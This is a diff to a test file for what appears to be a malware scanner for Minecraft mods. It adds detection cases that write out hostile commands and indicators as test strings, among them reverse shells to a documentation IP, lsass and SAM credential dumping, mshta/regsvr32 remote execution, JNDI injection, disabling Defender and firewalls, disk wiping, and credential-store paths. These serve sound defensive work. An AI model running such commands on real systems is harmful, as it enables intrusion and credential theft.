@@ -253,8 +253,450 @@ const pack = (path: string, download: string) =>
   );
 const modrinth = 'https://cdn.modrinth.com/data/a/b.jar';
 
+const loadNative = call('java/lang/System', 'load', '(Ljava/lang/String;)V');
+const pluginMessage = 'onPluginMessageReceived(Ljava/lang/String;Lorg/bukkit/entity/Player;[B)V';
+const encrypts = call(
+  ...(['javax/crypto/CipherOutputStream', '<init>', '(Ljava/io/OutputStream;)V'] as const),
+);
+
 // null: looks similar but must not match
 const cases: Record<RuleId, Case[]> = {
+  'EXEC-012': [
+    ['calls', 'medium', entry(call('W', 'VirtualAlloc'), call('W', 'CreateThread'))],
+    ['texts', 'medium', entry(text('VirtualAlloc', 'VirtualProtect'))],
+    ['memory alone', null, entry(call('W', 'VirtualAlloc'))],
+  ],
+  'EXEC-013': [
+    ['a call', 'medium', entry(call('W', 'SetThreadContext'))],
+    ['a text', 'medium', entry(text('NtUnmapViewOfSection'))],
+    ['a similar name', null, entry(call('W', 'setThreadContextName'))],
+  ],
+  'EXEC-014': [
+    ['the compiler', 'low', entry(call('javax/tools/ToolProvider', 'getSystemJavaCompiler'))],
+    ['another tool', null, entry(call('javax/tools/ToolProvider', 'getSystemDocumentationTool'))],
+  ],
+  'EXEC-015': [
+    [
+      'Adoptium',
+      'low',
+      entry(text('https://api.adoptium.net/v3/binary/latest/21/ga/windows/x64/jre')),
+    ],
+    ['the site', null, entry(text('https://adoptium.net/'))],
+  ],
+  'EXEC-016': [
+    [
+      'the archive',
+      'medium',
+      entry(text('https://www.python.org/ftp/python/3.12.1/python-3.12.1-embed-amd64.zip')),
+    ],
+    ['a package', 'medium', entry(text('python -m pip install pycryptodome'))],
+    ['the site', null, entry(text('https://www.python.org/'))],
+  ],
+  'EXEC-017': [
+    ['mshta', 'medium', entry(text('mshta http://example.com/a.hta'))],
+    ['regsvr32', 'medium', entry(text('regsvr32 /s /n /u /i:http://example.com/a.sct scrobj.dll'))],
+    ['a local file', null, entry(text('msiexec /i setup.msi'))],
+  ],
+  'EXEC-018': [
+    ['the call', 'medium', entry(text('[System.Reflection.Assembly]::Load($bytes)'))],
+    [
+      'a part of Windows',
+      null,
+      entry(text('[Reflection.Assembly]::LoadWithPartialName("System.Drawing")')),
+    ],
+  ],
+  'EXEC-019': [
+    ['wmic', 'medium', entry(text('wmic process call create "a.exe"'))],
+    ['a question', null, entry(text('wmic cpu get name'))],
+  ],
+  'EXEC-020': [
+    ['Bash', 'high', entry(text('bash -i >& /dev/tcp/203.0.113.7/4444 0>&1'))],
+    ['netcat', 'high', entry(text('nc 203.0.113.7 4444 -e /bin/sh'))],
+    ['a device', null, entry(text('/dev/tty'))],
+  ],
+  'EXEC-021': [
+    ['the socket', 'medium', entry(text('/var/run/docker.sock'))],
+    ['with all rights', 'medium', entry(text('docker run --privileged alpine'))],
+    ['an ordinary command', null, entry(text('docker run alpine'))],
+  ],
+  'EXEC-022': [
+    ['a note', 'high', entry(text('Your files have been encrypted!'))],
+    ['a feature', null, entry(text('Files are encrypted before the upload'))],
+  ],
+  'EXEC-023': [
+    ['Windows', 'low', entry(text('\\\\.\\PhysicalDrive0'))],
+    ['Linux', 'medium', entry(text('dd if=/dev/zero of=/dev/sda bs=1M'))],
+    ['a list of disks', null, entry(text('\\\\.\\PHYSICALDRIVE'))],
+  ],
+  'EXEC-024': [
+    ['the function', 'medium', entry(call('U', 'BlockInput'))],
+    ['the command', 'medium', entry(text('rundll32 user32.dll,LockWorkStation'))],
+    ['a similar name', null, entry(call('U', 'blockInput'))],
+  ],
+  'EXEC-025': [
+    ['a name', 'medium', entry(text('udp-flood'))],
+    ['a method', 'medium', entry(text('SynFlood'))],
+    ['water', null, entry(text('flood', 'block.flooded_cave'))],
+  ],
+  'LOAD-010': [
+    ['in one method', 'low', entry(text('https://example.com/a.dll'), connect, write, loadNative)],
+    [
+      'from a paste site',
+      'high',
+      entry(text('https://pastebin.com/raw/abcd1234'), connect, write, loadNative),
+    ],
+    ['a library of its own', null, entry(connect, write, loadNative)],
+  ],
+  'LOAD-011': [
+    ['in one method', 'medium', entry(decrypt, defines)],
+    ['decrypting alone', null, entry(decrypt)],
+  ],
+  'OBF-009': [
+    [
+      'a method',
+      'low',
+      entry(call('A', 'ALLATORIxDEMO', '(Ljava/lang/String;)Ljava/lang/String;')),
+    ],
+    ['another name', null, entry(call('A', 'allatori'))],
+  ],
+  'OBF-010': [
+    [
+      'a text',
+      'low',
+      entry(
+        text(
+          '\u2804\u2831\u2847\u28a3\u2819\u2856\u28f1\u280e\u2877\u2813\u28d5\u286a\u2839\u2874',
+        ),
+      ),
+    ],
+    ['a short bar', null, entry(text('\u28ff\u28ff\u28ff'))],
+    ['a filled bar', null, entry(text('\u28ff'.repeat(20)))],
+  ],
+  'CHAIN-010': [
+    ['what it found', 'medium', entry(copyIntoWalk, encrypts)],
+    ['a single file', null, entry(write, encrypts)],
+  ],
+  'BACK-003': [
+    ['a command', 'low', listener(pluginMessage, console)],
+    ['operator rights', 'low', listener(pluginMessage, setOp(1))],
+    ['only a message', null, listener(pluginMessage)],
+  ],
+  'BACK-004': [
+    ['in one method', 'low', listener('run(I)V', connect, console)],
+    ['only a connection', null, listener('run(I)V', connect)],
+  ],
+  'NET-017': [
+    ['an address', 'medium', entry(text(`http://${'a2b3c4d5'.repeat(7)}.onion/x`))],
+    ['a vegetable', null, entry(text('item.example.onion', 'farmersdelight.onion'))],
+  ],
+  'NET-018': [
+    ['DuckDNS', 'low', entry(text('panel.duckdns.org:4444'))],
+    ['the service', null, entry(text('https://www.duckdns.org/', 'duckdns.org'))],
+  ],
+  'NET-019': [
+    ['an address', 'medium', entry(text('ftp://user:secret@files.example.com/in'))],
+    ['without a password', null, entry(text('ftp://files.example.com/in'))],
+  ],
+  'NET-020': [
+    ['Telegram', 'medium', entry(text(`1234567890:AA${'x1Y2z'.repeat(6)}abc`))],
+    ['Discord', 'medium', entry(text(`MTIzNDU2Nzg5MDEyMzQ1Njc4.GaBcDe.${'x1Y2z'.repeat(6)}`))],
+    ['a placeholder', null, entry(text('YOUR_BOT_TOKEN_HERE'))],
+  ],
+  'NET-021': [
+    ['a link', 'medium', entry(text('https://2no.co/abcd'))],
+    ['another site', null, entry(text('https://example.com/2no.company'))],
+  ],
+  'NET-022': [
+    ['the text', 'medium', entry(text('${jndi:ldap://203.0.113.7/a}'))],
+    ['a filter', null, entry(text('${jndi:', 'jndi'))],
+  ],
+  'NET-023': [
+    ['the path', 'high', entry(text('\\\\tsclient\\C\\Users\\'))],
+    ['a word', null, entry(text('tsclient'))],
+  ],
+  'NET-024': [
+    ['the file', 'high', entry(text('autorun.inf'))],
+    ['a setting', null, entry(text('autorun'))],
+  ],
+  'NET-025': [
+    ['a share', 'medium', entry(text('\\\\192.168.0.5\\ADMIN$'))],
+    ['PsExec', 'medium', entry(text('psexec.exe -s cmd'))],
+    ['a folder', null, entry(text('\\\\server\\worlds'))],
+  ],
+  'NET-026': [
+    ['Windows', 'medium', entry(text('netsh interface portproxy add v4tov4 listenport=80'))],
+    ['SSH', 'medium', entry(text('ssh -N -R 8080:localhost:80 a@example.com'))],
+    ['a sign-in', null, entry(text('ssh a@example.com'))],
+  ],
+  'CRED-018': [
+    ['a call', 'medium', entry(call('V', 'VaultGetItem'))],
+    ['a command', 'medium', entry(text('vaultcmd /listcreds:"Web Credentials"'))],
+    ['a word', null, entry(text('vault', 'Vault'))],
+  ],
+  'CRED-019': [
+    ['the command', 'high', entry(text('rundll32 comsvcs.dll, MiniDump 640 lsass.dmp full'))],
+    ['the function', 'medium', entry(call('D', 'MiniDumpWriteDump'))],
+    ['a report', null, entry(text('hs_err.dmp'))],
+  ],
+  'CRED-020': [
+    ['the command', 'high', entry(text('reg save HKLM\\SAM sam.hiv'))],
+    ['another key', null, entry(text('reg save HKCU\\Software\\Example a.hiv'))],
+  ],
+  'CRED-021': [
+    ['KeePass', 'high', entry(text('*.kdbx'))],
+    ['Bitwarden', 'high', entry(text('nngceckbapebfimnlniiiahkandclblb'))],
+    ['a name', null, entry(text('Bitwarden'))],
+  ],
+  'CRED-022': [
+    ['Amazon', 'medium', entry(text('/.aws/credentials'))],
+    ['another file', null, entry(text('config/credentials'))],
+    [
+      'the library of Amazon',
+      null,
+      file(
+        'com/amazonaws/A.class',
+        codeClass('com/amazonaws/A', { 'run()V': method(text('~/.aws/credentials')) }),
+      ),
+    ],
+  ],
+  'CRED-023': [
+    ['Git', 'medium', entry(text('/.git-credentials'))],
+    ['Docker', 'medium', entry(text('.docker/config.json'))],
+    ['an ordinary file', null, entry(text('.gitignore'))],
+  ],
+  'CRED-024': [
+    ['a file', 'medium', entry(text('/.claude/.credentials.json'))],
+    ['settings', null, entry(text('/.claude/settings.json'))],
+  ],
+  'CRED-025': [
+    ['an extension', 'high', entry(text('bhghoamapcdpbohphigoooaddinpkbai'))],
+    ['Authy', 'high', entry(text('\\Authy Desktop\\Local Storage'))],
+    ['a word', null, entry(text('authenticator'))],
+  ],
+  'CRED-026': [
+    ['Riot', 'high', entry(text('RiotGamesPrivateSettings.yaml'))],
+    [
+      'Epic Games',
+      'high',
+      entry(text('\\EpicGamesLauncher\\Saved\\Config\\Windows\\GameUserSettings.ini')),
+    ],
+    ['a game', null, entry(text('GameUserSettings.ini'))],
+  ],
+  'CRED-027': [
+    ['Pidgin', 'high', entry(text('\\.purple\\accounts.xml'))],
+    ['Viber', 'high', entry(text('/ViberPC/'))],
+    ['a name', null, entry(text('WhatsApp', 'Viber'))],
+  ],
+  'CRED-028': [
+    ['WinSCP', 'high', entry(text('Software\\Martin Prikryl\\WinSCP 2\\Sessions'))],
+    ['PuTTY', 'high', entry(text('Software\\SimonTatham\\PuTTY\\Sessions'))],
+    ['a name', null, entry(text('PuTTY'))],
+  ],
+  'CRED-029': [
+    ['friends', 'medium', entry(text('https://discord.com/api/v9/users/@me/relationships'))],
+    ['a bot', null, entry(text('https://discord.com/api/v10/users/@me'))],
+  ],
+  'CRED-030': [
+    ['the file', 'medium', entry(text('/etc/shadow'))],
+    ['shaders', null, entry(text('/etc/shadows', 'shadow'))],
+  ],
+  'CRED-031': [
+    ['the command', 'high', entry(text('security find-generic-password -wa Chrome'))],
+    ['the file', 'high', entry(text('/Library/Keychains/login.keychain-db'))],
+    ['a word', null, entry(text('keychain'))],
+  ],
+  'CRED-032': [
+    ['Chrome', 'high', entry(text('Chrome Safe Storage'))],
+    ['a chest', null, entry(text('Safe Storage'))],
+  ],
+  'CRED-033': [
+    ['Bash', 'medium', entry(text('/.bash_history'))],
+    ['PowerShell', 'medium', entry(text('ConsoleHost_history.txt'))],
+    ['a history of its own', null, entry(text('command_history.txt'))],
+  ],
+  'CRED-034': [
+    ['the value', 'high', entry(text('UseLogonCredential'))],
+    ['another one', null, entry(text('UseCredential'))],
+  ],
+  'CRED-035': [
+    [
+      'macOS',
+      'high',
+      entry(text('display dialog "Enter your password" default answer "" with hidden answer')),
+    ],
+    ['Windows', 'medium', entry(call('C', 'CredUIPromptForWindowsCredentialsW'))],
+    ['a question', null, entry(text('display dialog "Hello"'))],
+  ],
+  'SPY-011': [
+    ['calls', 'low', entry(call('U', 'GetForegroundWindow'), call('U', 'GetWindowTextW'))],
+    ['one of them', null, entry(call('U', 'GetForegroundWindow'))],
+  ],
+  'SPY-012': [
+    ['calls', 'medium', entry(call('G', 'BitBlt'), call('G', 'GetDIBits'))],
+    ['PowerShell', 'medium', entry(text('$g.CopyFromScreen(0, 0, 0, 0, $size)'))],
+    ['one of them', null, entry(call('G', 'BitBlt'))],
+  ],
+  'SPY-013': [
+    ['Chromium', 'medium', entry(text('SELECT url, title, visit_count FROM urls'))],
+    ['Firefox', 'medium', entry(text('SELECT url FROM moz_places'))],
+    ['another table', null, entry(text('SELECT url FROM urls'))],
+  ],
+  'SPY-014': [
+    ['the key', 'low', entry(text('SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall'))],
+    ['a word', null, entry(text('Uninstall'))],
+  ],
+  'SPY-015': [
+    ['the mainboard', 'low', entry(text('wmic csproduct get uuid'))],
+    ['Windows', 'low', entry(text('MachineGuid'))],
+    ['a UUID', null, entry(text('uuid'))],
+  ],
+  'SPY-016': [
+    [
+      'firmware',
+      'medium',
+      entry(text('wmic path softwarelicensingservice get OA3xOriginalProductKey')),
+    ],
+    ['a word', null, entry(text('ProductKey'))],
+  ],
+  'SPY-017': [
+    ['administrators', 'medium', entry(text('net group "Domain Admins" /domain'))],
+    ['trusts', 'medium', entry(text('nltest /domain_trusts'))],
+    ['a domain', null, entry(text('domain'))],
+  ],
+  'SPY-018': [
+    ['STRRAT', 'medium', entry(text('keylogger', 'remote-cmd', 'rev-proxy'))],
+    ['CrowControl', 'medium', entry(text('keylogger_start', 'webcam_start'))],
+    ['one word', null, entry(text('keylogger'))],
+  ],
+  'PERSIST-012': [
+    ['the key', 'high', entry(text('SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\x'))],
+    ['a word', null, entry(text('Active Setup'))],
+  ],
+  'PERSIST-013': [
+    ['the value', 'high', entry(text('AppInit_DLLs'))],
+    ['a word', null, entry(text('AppInit'))],
+  ],
+  'PERSIST-014': [
+    ['the value', 'high', entry(text('UserInitMprLogonScript'))],
+    ['another one', null, entry(text('LogonScript'))],
+  ],
+  'PERSIST-015': [
+    ['the value', 'high', entry(text('SCRNSAVE.EXE'))],
+    ['a word', null, entry(text('screensaver'))],
+  ],
+  'PERSIST-016': [
+    ['the file', 'medium', entry(text('Microsoft.PowerShell_profile.ps1'))],
+    ['a script', null, entry(text('setup.ps1'))],
+  ],
+  'PERSIST-017': [
+    [
+      'the script',
+      'medium',
+      entry(text('Set s = CreateObject("WScript.Shell").CreateShortcut("a.lnk")')),
+    ],
+    ['a Java name', null, entry(text('createShortcut'))],
+  ],
+  'PERSIST-018': [
+    ['the function', 'high', entry(text('RtlSetProcessIsCritical'))],
+    ['a word', null, entry(text('critical'))],
+  ],
+  'PERSIST-019': [
+    ['the command', 'medium', entry(text('chattr +i /usr/bin/x'))],
+    ['a list', null, entry(text('lsattr /usr/bin/x'))],
+  ],
+  'PERSIST-020': [
+    [
+      'the setting',
+      'high',
+      entry(text('Software\\Policies\\Google\\Chrome\\ExtensionInstallForcelist')),
+    ],
+    ['a word', null, entry(text('ExtensionInstall'))],
+  ],
+  'PERSIST-021': [
+    ['the line', 'high', entry(text('tell application "System Events" to make login item at end'))],
+    ['a word', null, entry(text('login item'))],
+  ],
+  'PERSIST-022': [
+    ['sticky keys', 'high', entry(text('C:\\Windows\\System32\\sethc.exe'))],
+    ['another tool', null, entry(text('C:\\Windows\\System32\\calc.exe'))],
+  ],
+  'DEF-012': [
+    ['writes', 'medium', entry(text('C:\\Windows\\System32\\drivers\\etc\\hosts'), write)],
+    ['a command', 'medium', entry(text('echo 0.0.0.0 example.com >> /etc/hosts'))],
+    ['only reads', null, entry(text('/etc/hosts'))],
+  ],
+  'DEF-013': [
+    ['a text', 'high', entry(text('AmsiScanBuffer'))],
+    ['a call', 'high', entry(call('N', 'EtwEventWrite'))],
+    ['a similar name', null, entry(text('ScanBuffer'))],
+  ],
+  'DEF-014': [
+    ['Bash', 'medium', entry(text('history -c && exit'))],
+    ['switched off', 'medium', entry(text('unset HISTFILE'))],
+    ['a word', null, entry(text('history'))],
+  ],
+  'DEF-015': [
+    ['icacls', 'medium', entry(text('icacls a.exe /deny Everyone:(D)'))],
+    ['a look', null, entry(text('icacls a.exe'))],
+  ],
+  'DEF-016': [
+    ['the command', 'medium', entry(text('Remove-Item a.exe -Stream Zone.Identifier'))],
+    ['reading it', null, entry(text(':Zone.Identifier'))],
+  ],
+  'DEF-017': [
+    ['the BIOS', 'medium', entry(text('HARDWARE\\ACPI\\DSDT\\VBOX__'))],
+    ['a network card', 'medium', entry(text('08:00:27'))],
+    ['a time', null, entry(text('08:00:00'))],
+  ],
+  'DEF-018': [
+    ['a name', 'medium', entry(text('AvastUI.exe'))],
+    ['another program', null, entry(text('gui.exe'))],
+  ],
+  'DEF-019': [
+    ['Defender', 'high', entry(text('sc stop WinDefend'))],
+    ['updates', 'high', entry(text('net stop wuauserv'))],
+    ['another service', null, entry(text('net stop MinecraftServer'))],
+  ],
+  'DEF-020': [
+    ['the value', 'medium', entry(text('SmartScreenEnabled'))],
+    ['a word', null, entry(text('SmartScreen'))],
+  ],
+  'DEF-021': [
+    ['iptables', 'high', entry(text('iptables -F'))],
+    ['ufw', 'high', entry(text('sudo ufw disable'))],
+    ['opens a port', null, entry(text('ufw allow 25565'))],
+  ],
+  'DEF-022': [
+    ['Windows', 'high', entry(text('certutil -addstore -f ROOT a.der'))],
+    ['Java', 'medium', entry(text('keytool -import -alias a -file a.crt'))],
+    ['a list', null, entry(text('certutil -store'))],
+  ],
+  'DEF-023': [
+    ['the value', 'medium', entry(text('AutoConfigURL'))],
+    ['a setting of its own', null, entry(text('ProxyServer', 'proxy'))],
+  ],
+  'DEF-024': [
+    ['a program', 'medium', entry(text('%APPDATA%\\RuntimeBroker.exe'))],
+    ['in pieces', 'medium', entry(text('APPDATA', 'svchost.exe'))],
+    ['the real one', null, entry(text('C:\\Windows\\System32\\svchost.exe'))],
+  ],
+  'DEF-025': [
+    ['the command', 'high', entry(text('sc create x type= kernel binPath= a.sys'))],
+    ['the function', 'high', entry(call('N', 'NtLoadDriver'))],
+    ['a video driver', null, entry(text('driver.sys'))],
+  ],
+  'DEF-026': [
+    ['the command', 'high', entry(text('bcdedit /set {current} safeboot network'))],
+    ['a word', null, entry(text('safeboot'))],
+  ],
+  'MAN-004': [
+    ['Java', 'medium', manifest('Implementation-Title: Java(TM) Platform SE Runtime')],
+    ['another vendor', null, manifest('Implementation-Vendor: Example')],
+  ],
+  'FILE-007': [
+    ['a script', 'low', file('x/main.py', 'print(1)')],
+    ['another file', null, file('x/main.txt', 'print(1)')],
+  ],
   'GAME-001': [
     ['pays a fixed player', 'high', entry(text('/pay Thief_99 100000'), sendCommand)],
     ['with an amount that is put in', 'high', entry(text('pay Thief_99 \u0001'), sendCommand)],
@@ -596,6 +1038,43 @@ const cases: Record<RuleId, Case[]> = {
     ['Linux', 'high', entry(text('/etc/ld.so.preload'))],
     ['another key', null, entry(text('SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion'))],
   ],
+  'CRED-015': [
+    ['the key in Local State', 'high', entry(text('app_bound_encrypted_key'))],
+    ['the key of Windows', 'high', entry(text('Google Chromekey1'))],
+    ['another key', null, entry(text('encrypted_key'))],
+  ],
+  'CRED-016': [
+    ['the cache', 'high', entry(text('\\Microsoft\\TokenBroker\\Cache'))],
+    ['the files', 'high', entry(text('*.tbres'))],
+    ['a broker of its own', null, entry(text('TokenBroker'))],
+  ],
+  'CRED-017': [
+    ['Exodus', 'high', entry(text('\\exodus\\app-26.1.5\\resources\\app.asar'))],
+    ['another app', null, entry(text('resources\\app.asar'))],
+  ],
+  'SPY-010': [
+    ['the function', 'high', entry(text('CreateDesktopW'))],
+    ['the commands', 'high', entry(text('HVNC_INPUT|'))],
+    ['a desktop shortcut', null, entry(text('createDesktopShortcut'))],
+  ],
+  'PERSIST-011': [
+    [
+      'the key',
+      'medium',
+      entry(text('Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\StartupApproved\\Run')),
+    ],
+    ['a word', null, entry(text('StartupApproved'))],
+  ],
+  'NET-016': [
+    ['the registry', 'medium', entry(text('0x00000000000C2E074eC69A0dFb2997BA6C7d2e1e'))],
+    ['the question', 'medium', entry(text('0x59d1d43c'))],
+    ['a domain', null, entry(text('vitalik.eth'))],
+  ],
+  'DEF-011': [
+    ['the option', 'low', entry(text('-agentlib:jdwp'))],
+    ['the word alone', 'low', entry(text('jdwp'))],
+    ['debug logging', null, entry(text('debug'))],
+  ],
   'DEF-009': [
     ['the task manager', 'high', entry(text('DisableTaskMgr'))],
     ['ending it', 'high', entry(text('taskkill /IM taskmgr.exe /T /F'))],
@@ -803,6 +1282,8 @@ const cases: Record<RuleId, Case[]> = {
   ],
   'EXEC-005': [
     ['a browser', 'medium', entry(text('taskkill /F /IM chrome.exe'))],
+    ['Steam', 'medium', entry(text('taskkill /F /IM steam.exe'))],
+    ['the desktop', 'medium', entry(text('taskkill /f /im explorer.exe'))],
     ['another program', null, entry(text('taskkill /F /IM java.exe'))],
   ],
   'NET-015': [
@@ -1782,6 +2263,9 @@ it('no pattern takes long for a hostile text', async () => {
       '1.',
       'http://1',
     ],
+    ...['taskkill ', 'net user ', 'ssh ', 'nc ', 'wmic ', 'reg ', 'sc create ', 'certutil '],
+    ...['AppData/', '%temp%', '\\\\a', 'ftp://a', 'a:', 'display dialog ', 'visit_count '],
+    ...['>> /etc/', 'MMMMMMMM', '1234567890:AA', '\u28ff', 'set-service ', 'internet settings '],
   ].map((unit) => unit.repeat(size / unit.length));
   for (const { id, pattern } of textRules) {
     for (const value of repeated) {
